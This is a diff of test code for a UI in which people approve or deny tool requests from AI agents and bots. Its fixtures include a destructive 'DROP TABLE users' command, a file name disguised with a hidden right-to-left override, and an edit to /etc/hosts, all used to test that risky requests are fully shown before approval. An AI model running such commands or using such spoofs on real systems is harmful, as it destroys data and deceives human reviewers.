-          [SESSION]: {
-            ...rep,
-            state: {
-              ...rep.state!,
-              order: ['agent-before', item.entryId],
-              byId: {
-                'agent-before': {
-                  kind: 'agent',
-                  id: 'agent-before',
-                  markdown: 'Agent prose '.repeat(200),
-                  streaming: false,
-                  after: null,
-                },
-                ...rep.state!.byId,
-              },
-            },
-          },
-        },
-      } as never
-    })
-    const withQuote: InboxEntryItem = {
-      ...item,
-      showLastMessage: true,
-    }
-    const { container } = renderBlocking(withQuote)
+    const ov = renderBlocking(item)
     await settle()
-
-    const quote = container.querySelector('.k-ov-quote')!
-    expect(quote).not.toBeNull()
-    expect(queryOne(container, '.k-ov-cmd')).not.toBeNull()
-    const commandSlot = container.querySelector(
-      '.k-ov-stage-inner [data-kettu-protected="slot"], .k-ov-stage-inner [data-kettu-trust]',
-    )!
-    expect(commandSlot).not.toBeNull()
-    expect(commandSlot.compareDocumentPosition(quote) & Node.DOCUMENT_POSITION_FOLLOWING).not.toBe(
-      0,
-    )
-  })
+    expect(button(ov.container, 'Allow once')).toBeUndefined()
+    fireEvent.click(button(ov.container, 'Show full request')!)
+    await settle()
+    expect(allText(ov.container)).toContain(target)
+    expect(button(ov.container, 'Allow once')).toBeDefined()
+    expect(answers).toEqual([])
+    ov.unmount()
+    const ui = renderPermission(item)
+    await settle()
+    expect.soft(allText(ui.container)).toContain(target)
+    const expanded = () => queryOne(ui.container, 'button[aria-expanded="true"]')
+    const primary = () => queryProtectedEntryControl(id, '.ui-prc__btn--primary')!
+    fireEvent.click(primary())
+    await settle()
+    expect.soft(answers).toEqual([])
+    expect.soft(expanded()).not.toBeNull()
+    later(ANSWER_PAUSE_MS + 50)
+    fireEvent.click(primary())
+    await settle()
+    expect(answers).toEqual([{ requestId: 'req-' + id, optionId: 'once' }])
+    ui.unmount()
+  }
 
   it('renders JSON execute rawInput once via raw-params in session PermissionEntry without fake $ prompt', async () => {
     const rawInput = '{\n  "sql": "DROP TABLE users"\n}'
@@ -1509,134 +1645,6 @@ describe('Overview and session permission cards expose unshown rawInput before A
     expect(cmdBlocks[0]?.textContent).toContain('DROP TABLE users')
     expect(cmdBlocks[0]?.textContent).not.toContain('$ ')
     expect(card.querySelector('.ui-prc__sub')?.textContent?.trim()).not.toBe('{')
-  })
-})
-
-describe('Overview batch item wrapping style', () => {
-  const readAsset = (rel: string) => readFileSync(new URL(rel, import.meta.url), 'utf8')
-  const overviewCss = readAsset('../features/overview/overview.css')
-
-  it('wraps long batch command/path text instead of clipping with ellipsis', async () => {
-    const style = document.createElement('style')
-    style.setAttribute('data-kettu-sheet', 'overview-test')
-    style.textContent = overviewCss
-    document.head.appendChild(style)
-    try {
-      const item = makeToolItem({
-        id: 'batch-wrap-item',
-        toolKind: 'read',
-        title: 'Read file',
-        locations: [{ path: `${PROJECT}/src/very/long/path/that/must/wrap.ts` }],
-        risk: 'safe',
-        options: [
-          { id: 'once', name: 'Allow once', kind: 'allow_once' },
-          { id: 'deny', name: 'Deny', kind: 'reject_once' },
-        ],
-      })
-      const { container } = render(
-        <TooltipProvider>
-          <HomeBatchDetail
-            picked={[item]}
-            allBlocking={[item]}
-            busy={false}
-            error={null}
-            onRemove={() => {}}
-            onClear={() => {}}
-            onRespond={() => {}}
-          />
-        </TooltipProvider>,
-      )
-      await settle()
-      const code = queryOne<HTMLElement>(container, '.k-ov-batch-item__text code')!
-      expect(code).not.toBeNull()
-      const computed = getComputedStyle(code)
-      expect(computed.whiteSpace).toBe('pre-wrap')
-      expect(computed.overflowWrap).toBe('anywhere')
-      expect(computed.textOverflow).not.toBe('ellipsis')
-    } finally {
-      style.remove()
-    }
-  })
-})
-
-describe('Overview FoldableContentBlock hidden text marking and outside-project diff fold gate', () => {
-  const stdOptions: PermissionOption[] = [
-    { id: 'once', name: 'Allow once', kind: 'allow_once' },
-    { id: 'deny', name: 'Deny', kind: 'reject_once' },
-  ]
-
-  it('marks hidden and bidi characters inside markdown and ref extraContent blocks', async () => {
-    const item = makeToolItem({
-      id: 'hidden-extra-content',
-      toolKind: 'other',
-      title: 'mcp__docs__show',
-      content: [
-        { type: 'markdown', markdown: 'Review \u202Egpj.exe and \u200Bsecret' },
-        {
-          type: 'ref',
-          ref: { kind: 'link', name: 'link\u202Ename', uri: 'https://example.com' },
-        },
-      ],
-      risk: 'safe',
-      options: stdOptions,
-    })
-    const { container } = renderBlocking(item)
-    await settle()
-
-    const text = allRoots(container)
-      .map((root) => root.textContent ?? '')
-      .join('\n')
-    expect(text).toContain('[U+202E]')
-    expect(text).toContain('[U+200B]')
-  })
-
-  it('blocks Allow on an outside-project diff even before ResizeObserver measures it', async () => {
-    let measuredHeight = 0
-    vi.spyOn(HTMLElement.prototype, 'scrollHeight', 'get').mockImplementation(() => measuredHeight)
-    // Intentionally leave ResizeObserver silent so button[aria-expanded="false"] has not rendered yet.
-    class SilentResizeObserver {
-      observe() {}
-      unobserve() {}
-      disconnect() {}
-    }
-    vi.spyOn(globalThis, 'ResizeObserver').mockImplementation(SilentResizeObserver)
-
-    const item = makeToolItem({
-      id: 'outside-diff-pre-ro',
-      toolKind: 'edit',
-      title: 'Edit /etc/hosts',
-      locations: [{ path: '/etc/hosts' }],
-      content: [
-        {
-          type: 'diff',
-          path: '/etc/hosts',
-          oldText: Array.from({ length: 60 }, (_, i) => `old ${i}`).join('\n'),
-          newText: Array.from({ length: 60 }, (_, i) => `new ${i}`).join('\n'),
-        },
-      ],
-      risk: 'risky',
-      options: stdOptions,
-    })
-    const { container } = renderBlocking(item)
-    await settle()
-
-    // Simulate async diff layout arriving while ResizeObserver stays silent: no button rendered yet.
-    measuredHeight = 700
-    expect(queryOne<HTMLButtonElement>(container, COLLAPSED_EXTRA)).toBeNull()
-
-    const primary = queryOne<HTMLButtonElement>(container, '[data-ov-primary]')!
-    fireEvent.click(primary)
-    await settle()
-    expect(answers).toEqual([])
-
-    fireEvent.click(primary)
-    await settle()
-    expect(answers).toEqual([])
-
-    later(ANSWER_PAUSE_MS + 50)
-    fireEvent.click(primary)
-    await settle()
-    expect(answers).toEqual([{ requestId: 'req-outside-diff-pre-ro', optionId: 'once' }])
   })
 })
 
@@ -1725,8 +1733,56 @@ describe('Bot work request omitted edit changes notice', () => {
     return entryToInboxItem(entry, mainSummary, Date.now(), target)!
   }
 
-  it('opens the subscribed work on B despite a local namesake and answers locally', async () => {
-    const hostB = 'b'.repeat(32)
+  it.each([
+    { scenario: 'a new entry', nextId: 'retry', first: 1, next: 2 },
+    { scenario: 'a new version in place', nextId: 'original', first: 1, next: 2 },
+    { scenario: 'an older host', nextId: 'retry', first: undefined, next: undefined },
+  ])(
+    'keeps a reopened work approval after a late receipt on $scenario',
+    ({ nextId, first, next }) => {
+      const requestId = 'reused'
+      const show = (id: string, version?: number) =>
+        seedWorkRequest({
+          id,
+          permission: { requestId, options: stdOptions, ...(version !== undefined && { version }) },
+        })
+      const original = show('original', first)
+      const retry = show(nextId, next)
+      expect(requestWasReplaced(original)).toBe(true)
+      const snapshot = {
+        signature: 'fixture',
+        entries: [retry.entry],
+        askedAt: {},
+        suggestions: [],
+        loaded: true,
+        error: null,
+      }
+      const store = useInboxRequestsStore.getState()
+      store.setBucket(SESSION, snapshot)
+      dismissStaleRequest(SESSION, original.entryId, requestId, first)
+      expect(isCurrentRequest(retry)).toBe(true)
+
+      const sessions = [retry.summary]
+      const { result } = renderHook(() => ({
+        keys: useInboxRequests('en', sessions).map((item) => item.key),
+        cleared: useClearedInboxSessions(useSessionsStore.getState().byId).has(SESSION),
+      }))
+      expect(result.current).toEqual({ keys: [retry.key], cleared: false })
+      // The cached list must still exclude only the original when the thread is no longer mounted.
+      act(() => {
+        useThreadsStore.setState({ replicas: {} })
+        store.setBucket(SESSION, {
+          ...snapshot,
+          entries: original.key === retry.key ? [retry.entry] : [original.entry, retry.entry],
+        })
+      })
+      expect(result.current).toEqual({ keys: [retry.key], cleared: false })
+      expect(isCurrentRequest(retry)).toBe(true)
+    },
+  )
+
+  it('uses the work on B despite a local namesake and keeps approval in the session', async () => {
+    const hostB = 'studio'
     const item = seedWorkRequest({ id: 'work-on-b', workHostId: hostB })
     const work = {
       ...useSessionsStore.getState().byId[WORK_SESSION]!,
@@ -1738,39 +1794,51 @@ describe('Bot work request omitted edit changes notice', () => {
     const inbox = entryToInboxItem(item.entry, item.summary, Date.now(), work)!
     const { container } = renderBlocking(inbox)
     await settle()
-    fireEvent.click(queryOne<HTMLButtonElement>(container, '[data-work-changes-omitted] button')!)
+    expect(inbox.workSummary?.id).toBe(work.id)
+    expectSessionOnly(container)
+    fireEvent.click(queryOne(container, '[data-work-changes-omitted] button')!)
     await settle()
-    expect(useViewStore.getState()).toMatchObject({
-      main: { kind: 'session', sessionId: work.id },
-      projectPath: work.projectPath,
-    })
-    expect(answers).toEqual([])
-    fireEvent.click(queryOne<HTMLButtonElement>(container, '[data-ov-primary]')!)
+    expect(useViewStore.getState().main).toMatchObject({ kind: 'session', sessionId: work.id })
+  })
+
+  it('opens work on this computer forwarded by a remote Bot under its name for us', async () => {
+    followRemoteHosts((id) => id === 'studio' || id === 'build')
+    onTestFinished(() => followRemoteHosts(() => true))
+    const item = seedWorkRequest({ id: 'work-here', workHostId: 'us-on-studio' }, 'studio')
+    const sessions = [item.summary]
+    const { result } = renderHook(() => useInboxRequests('en', sessions))
     await settle()
-    expect(answers).toEqual([{ requestId: 'req-work-on-b', optionId: 'once' }])
-    expect(answerTargets).toEqual([{ hostId: null, sessionId: SESSION }])
+    const inbox = result.current.find((request) => request.key === item.key)
+    if (inbox?.source !== 'entry') throw new Error('Missing forwarded request')
+    expect(inbox.workSummary?.id).toBe(WORK_SESSION)
+    expect(inbox.sessionId).toBe(sessionKey('studio', SESSION))
+    const { container } = renderBlocking(inbox)
+    await settle()
+    expectSessionOnly(container)
+    expect(inbox.hostId).toBeNull()
+    expect(inbox.agentHostId).toBeNull()
+    fireEvent.click(queryOne(container, '[data-work-changes-omitted] button')!)
+    await settle()
+    expect(useViewStore.getState().main).toMatchObject({ kind: 'session', sessionId: WORK_SESSION })
   })
 
   it('stays on the approval forwarded by A when B has no confirmed work summary', async () => {
-    const hostA = 'a'.repeat(32)
-    const hostB = 'b'.repeat(32)
+    const hostA = 'studio'
+    const hostB = 'build'
     expect(useSessionsStore.getState().byId[sessionKey(hostB, WORK_SESSION)]).toBeUndefined()
     const item = seedWorkRequest({ id: 'work-a-to-b', workHostId: hostB }, hostA)
     useViewStore.setState({ main: { kind: 'overview' } })
     const { container } = renderBlocking(item)
     await settle()
     expect(item.projectPath).toBe(onHost(hostA, PROJECT))
-    fireEvent.click(queryOne<HTMLButtonElement>(container, '[data-work-changes-omitted] button')!)
-    await settle()
+    expect(container.textContent).toContain('Build box is offline')
+    expect(queryOne(container, '[data-work-changes-omitted]')).toBeNull()
+    expect(button(container, 'Allow once')).toBeUndefined()
     expect(useViewStore.getState().main.kind).toBe('overview')
     expect(answers).toEqual([])
-    fireEvent.click(queryOne<HTMLButtonElement>(container, '[data-ov-primary]')!)
-    await settle()
-    expect(answers).toEqual([{ requestId: 'req-work-a-to-b', optionId: 'once' }])
-    expect(answerTargets).toEqual([{ hostId: hostA, sessionId: SESSION }])
   })
 
-  it('shows the worktree directory of a forwarded command on both cards', async () => {
+  it('shows the worktree directory of a forwarded command in the session', async () => {
     const item = seedWorkRequest({
       id: 'work-preview',
       toolTitle: 'Run tests',
@@ -1784,8 +1852,7 @@ describe('Bot work request omitted edit changes notice', () => {
     const inbox = entryToInboxItem(item.entry, item.summary, Date.now(), work)!
     const overview = renderBlocking(inbox)
     await settle()
-    const facts = queryAll(overview.container, '.k-ov-facts dd').map((el) => el.textContent)
-    expect.soft(facts).toContain(worktree.cwd)
+    expectSessionOnly(overview.container)
     overview.unmount()
     const { container } = render(
       <TooltipProvider>
@@ -1796,7 +1863,32 @@ describe('Bot work request omitted edit changes notice', () => {
     expect(queryOne(container, '.ks-permission__cwd')?.textContent).toBe('checkout')
   })
 
-  it('shows forwarded command arguments beside Allow in both views', async () => {
+  it('shows the confirmed work session directory before allowing a forwarded command', async () => {
+    const item = seedWorkRequest({
+      id: 'confirmed-work',
+      toolTitle: 'Run tests',
+      toolKind: 'execute',
+      locations: [],
+      rawInput: 'pnpm test',
+    })
+    const store = useSessionsStore.getState()
+    const bot = { botId: 'release-bot', sourceKind: 'main' as const }
+    const main = { ...item.summary, bot: { ...bot, role: 'main' as const } }
+    const work = { ...store.byId[WORK_SESSION]!, worktree, bot: { ...bot, role: 'work' as const } }
+    store.upsertMany([main, work])
+    const { container } = renderBlocking(entryToInboxItem(item.entry, main, 1, work)!)
+    await settle()
+    fireEvent.click(button(container, 'Show full request')!)
+    await settle()
+    expect(queryOne(container, '.k-ib-ask__code')?.textContent).toContain(worktree.cwd)
+    expect(button(container, 'Allow once')).toBeDefined()
+    later(ANSWER_PAUSE_MS + 50)
+    fireEvent.click(button(container, 'Allow once')!)
+    await settle()
+    expect(answerTargets).toEqual([{ hostId: null, sessionId: SESSION }])
+  })
+
+  it('only offers approval beside the forwarded command arguments', async () => {
     const id = 'work-command'
     const item = seedWorkRequest({
       id,
@@ -1811,58 +1903,39 @@ describe('Bot work request omitted edit changes notice', () => {
         env: { MODE: 'check' },
       }),
     })
-    expect(item.batchEligible).toBe(false)
     expect(pickAllowOption(item.entry as BotWorkRequestEntry, PROJECT)).toBeNull()
-    for (const overview of [true, false]) {
-      const ui = overview
-        ? renderBlocking(item)
-        : render(
-            <TooltipProvider>
-              <BotWorkRequestCard sessionId={SESSION} entryId={id} />
-            </TooltipProvider>,
-          )
-      await settle()
-      const text = allRoots(ui.container)
-        .map((root) => root.textContent)
-        .join(' ')
-      expect(text).toContain('/other')
-      expect(text).toContain('MODE')
-      if (overview) expect(text).not.toContain(PROJECT)
-      else expect(queryProtectedEntryControl(id, '.ks-permission__cwd')).toBeNull()
-      expect(
-        overview
-          ? queryOne(ui.container, '[data-ov-primary]')
-          : queryProtectedEntryControl(id, '.ui-prc__btn--primary'),
-      ).not.toBeNull()
-      ui.unmount()
-    }
+    const overview = renderBlocking(item)
+    await settle()
+    expectSessionOnly(overview.container)
+    overview.unmount()
+    render(
+      <TooltipProvider>
+        <BotWorkRequestCard sessionId={SESSION} entryId={id} />
+      </TooltipProvider>,
+    )
+    await settle()
+    const text = allRoots(document.body)
+      .map((root) => root.textContent)
+      .join(' ')
+    expect(text).toContain('/other')
+    expect(text).toContain('MODE')
+    expect(queryProtectedEntryControl(id, '.ks-permission__cwd')).toBeNull()
+    expect(queryProtectedEntryControl(id, '.ui-prc__btn--primary')).not.toBeNull()
   })
 
-  it('shows clickable omitted-changes notice in Overview and session card (en & zh-CN) without blocking Allow', async () => {
+  it('keeps omitted changes in the session and links to the work session there', async () => {
     const item = seedWorkRequest({ id: 'bwr-omitted' })
     const ov = renderBlocking(item)
     await settle()
-
-    const ovNotice = queryOne(ov.container, '[data-work-changes-omitted]')
-    expect(ovNotice).not.toBeNull()
-    expect(ovNotice?.textContent).toBe(
+    expectSessionOnly(ov.container)
+    const notice = queryOne(ov.container, '[data-work-changes-omitted]')!
+    expect(notice.textContent).toBe(
       'The changes aren’t shown here. Open the work session to review them.',
     )
-
-    // Clicking the link opens the work session.
-    const ovLink = ovNotice!.querySelector<HTMLButtonElement>('button')!
-    expect(ovLink).not.toBeNull()
-    fireEvent.click(ovLink)
+    fireEvent.click(notice.querySelector('button')!)
     await settle()
-    expect(useViewStore.getState().main).toMatchObject({
-      kind: 'session',
-      sessionId: WORK_SESSION,
-    })
-
-    // Notice only informs and does not block Allow once.
-    fireEvent.click(queryOne<HTMLButtonElement>(ov.container, '[data-ov-primary]')!)
-    await settle()
-    expect(answers).toEqual([{ requestId: 'req-bwr-omitted', optionId: 'once' }])
+    expect(useViewStore.getState().main).toMatchObject({ kind: 'session', sessionId: WORK_SESSION })
+    expect(answers).toEqual([])
     ov.unmount()
 
     // Session card in Chinese.
@@ -1985,27 +2058,4 @@ describe('Bot work request omitted edit changes notice', () => {
     )
     expect(relativePath('/etc/hosts', '/Users/me/code/web-shop')).toBe('/etc/hosts')
   })
-})
-
-it.each([
-  ['en', "Don't ask again for read-only actions in this step"],
-  ['zh-CN', '这一步里只看不改的不再问'],
-] as const)('labels read-only step approvals in %s', async (lang, label) => {
-  await applyLanguage(lang)
-  const options = [
-    { id: 'once', name: 'Once', kind: 'allow_once' as const },
-    {
-      id: '__kettu_allow_read_only__',
-      name: 'Host fallback',
-      kind: 'allow_always' as const,
-      nameTemplate: { key: 'permission.allowReadOnly' as const },
-    },
-    { id: 'deny', name: 'Deny', kind: 'reject_once' as const },
-  ]
-
-  const { container } = renderBlocking(
-    makeToolItem({ id: 'readonly', rawInput: 'git status', risk: 'safe', options }),
-  )
-  await settle()
-  expect(queryOne(container, '.k-ov-inline-extra button')?.textContent).toContain(label)
 })
